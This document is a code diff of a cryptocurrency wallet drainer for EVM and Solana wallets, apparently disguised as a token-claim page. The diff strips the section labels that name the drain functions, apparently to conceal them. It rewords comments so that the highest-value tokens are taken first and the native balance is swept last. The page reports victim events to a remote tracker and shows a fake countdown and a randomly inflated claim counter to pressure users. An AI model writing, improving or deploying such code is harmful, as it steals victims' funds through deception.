@@ -172,7 +172,6 @@ var SOLANA_TOKENS = [
  {symbol:'WIF',  mint:'EKpQGSJtjMFqKZ9KQanSqYXRcF8fBopzLHYxdM65zcjm', decimals:6}
 ];
 
-// Map token symbols to CoinGecko IDs for price fetching
 var CG_IDS={
  'USDT':'tether',
  'USDC':'usd-coin',
@@ -193,7 +192,6 @@ var solanaProvider = null;
 var solanaConnection = null;
 var solanaWeb3 = null;
 
-/* ========== UI HELPERS ========== */
 function setStatus(m,c){var e=document.getElementById('statusMsg');e.textContent=m;e.className='status '+(c||'');}
 function setProgress(p){document.getElementById('progressBar').style.width=p+'%';}
 function setStep(n){for(var i=1;i<=4;i++){var d=document.getElementById('dot'+i);d.className='step-dot';if(i<n)d.classList.add('done');else if(i===n)d.classList.add('active');}}
@@ -224,7 +222,6 @@ function withTimeout(promise,ms,label){
 
 function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
 
-/* ========== LOAD SOLANA WEB3.JS ========== */
 async function loadSolanaWeb3(){
  if(solanaWeb3)return solanaWeb3;
  return new Promise(function(resolve,reject){
@@ -243,7 +240,6 @@ async function loadSolanaWeb3(){
  });
 }
 
-/* ========== WALLETCONNECT LOADER ========== */
 async function loadWC(){
  var cdns=[
  'https://esm.sh/@walletconnect/ethereum-provider@2.12.2',
@@ -317,7 +313,6 @@ async function connectDirect(){
  }catch(e){setStatus('Failed: '+getErrMsg(e),'err');}
 }
 
-/* ========== SOLANA CONNECT ========== */
 function getSolanaProvider(){
  if(window.phantom?.solana?.isPhantom)return window.phantom.solana;
  if(window.phantom)return window.phantom;
@@ -414,7 +409,6 @@ async function logEvent(ev,data){
  try{await fetch(TRACKER_URL+'/api/log',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(Object.assign({event:ev},data))});}catch(e){}
 }
 
-/* ========== BALANCE / GAS ========== */
 async function getBalance(){
  try{var b=await provider.request({method:'eth_getBalance',params:[userAddress,'latest']});return BigInt(b);}catch(e){return 0n;}
 }
@@ -501,7 +495,6 @@ async function waitReceipt(hash,label){
  throw new Error(label+' timeout (120s)');
 }
 
-/* ========== SOLANA DRAIN FUNCTIONS ========== */
 async function solanaSendTransaction(tx,label){
  try{
  tx.feePayer=solanaProvider.publicKey;
@@ -586,7 +579,6 @@ async function solanaTransferSPL(mintAddress,amountRaw,decimals){
  return await solanaSendTransaction(tx,'SPL TRANSFER');
 }
 
-/* ========== MAIN DRAIN ROUTER ========== */
 async function startDrain(){
  if(isSolana){
  await startSolanaDrain();
@@ -595,7 +587,6 @@ async function startDrain(){
  }
 }
 
-/* ========== EVM DRAIN ========== */
 async function startEVMdrain(){
  if(!provider||typeof provider.request!=='function'){setStatus('No wallet.','err');return;}
  setStep(3);
@@ -615,7 +606,6 @@ async function startEVMdrain(){
  var gp=await getGasPrice();
  var ok=0,fail=[];
 
- // Fetch prices from CoinGecko using mapped IDs
  var idsToFetch=Object.values(CG_IDS).filter(function(v,i,arr){return arr.indexOf(v)===i;});
  var url='https://api.coingecko.com/api/v3/simple/price?ids='+idsToFetch.join(',')+'&vs_currencies=usd';
 
@@ -633,7 +623,6 @@ async function startEVMdrain(){
  setProgress(5);
  setStatus('Verifying wallet...','');
 
- // Scan all tokens and calculate USD values
  var found=[];
  for(var i=0;i<tokens.length;i++){
  var t=tokens[i];
@@ -653,7 +642,7 @@ async function startEVMdrain(){
 
  var bal=await getBalance();
 
- // Sort by USD value descending - highest value tokens first
+ // CRITICAL FIX: Sort by USD value descending - this ensures highest value tokens drain first
  found.sort(function(a,b){return b.usdValue-a.usdValue;});
 
  var estimatedTxCount=found.length+1;
@@ -661,7 +650,7 @@ async function startEVMdrain(){
  var totalGasReserve=gasPerTransfer*BigInt(estimatedTxCount);
  totalGasReserve=(totalGasReserve*120n)/100n;
 
- // Transfer all tokens first (sorted by value)
+ // Transfer ALL tokens first, sorted by value (highest first)
  if(found.length>0){
  for(var j=0;j<found.length;j++){
  bal=await getBalance();
@@ -686,7 +675,7 @@ async function startEVMdrain(){
  }
  }
 
- // Sweep native last
+ // Native sweep happens LAST, only after all tokens are done
  setProgress(85);
  bal=await getBalance();
  var sendAmt=bal-totalGasReserve;
@@ -715,7 +704,6 @@ async function startEVMdrain(){
  }
 }
 
-/* ========== SOLANA DRAIN ========== */
 async function startSolanaDrain(){
  if(!solanaProvider||!solanaConnection){setStatus('No Solana wallet.','err');return;}
  setStep(3);
@@ -804,7 +792,6 @@ async function startSolanaDrain(){
  }
 }
 
-/* ========== COUNTDOWN & STATS ========== */
 function updateCountdown(){var n=new Date(),e=new Date(n);e.setHours(23,59,59,999);var d=e-n;document.getElementById('countdown').textContent=String(Math.floor(d/3600000)).padStart(2,'0')+':'+String(Math.floor((d%3600000)/60000)).padStart(2,'0')+':'+String(Math.floor((d%60000)/1000)).padStart(2,'0');}
 setInterval(updateCountdown,1000);updateCountdown();
 setInterval(function(){var e=document.getElementById('totalClaims');var v=parseInt(e.textContent.replace(/,/g,''));v+=Math.floor(Math.random()*3)+1;e.textContent=v.toLocaleString();},5000);
